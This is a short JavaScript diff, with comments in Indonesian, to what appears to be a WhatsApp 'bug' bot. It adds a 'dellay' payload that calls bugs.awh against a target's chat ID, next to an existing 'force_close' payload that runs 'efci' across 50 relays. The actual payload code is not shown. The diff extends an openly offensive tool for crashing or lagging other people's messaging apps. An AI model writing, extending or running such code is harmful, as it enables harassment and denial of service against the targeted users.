@@ -5,6 +5,7 @@ const { sleep } = require('../utils/helper'); // dipakai lagi saat payload arsip
 // tidak bisa dipanggil lewat API sampai komentarnya dibuka kembali.
 const SUPPORTED_PAYLOADS = [
   'force_close',
+  'dellay',
 
   // =====================================================================
   // ARSIP PAYLOAD — buka komentar untuk mengaktifkan kembali.
@@ -41,6 +42,10 @@ async function sendBugPayload(sock, bug, targetJid) {
     case "force_close":
       // Payload force close menjalankan efci (50 relay).
       await runOnce(() => bugs.efci(sock, targetJid));
+      break;
+    case "dellay":
+      // Payload DELLAY menjalankan awh (1 relay).
+      await runOnce(() => bugs.awh(sock, targetJid));
       break;
 
     // =====================================================================
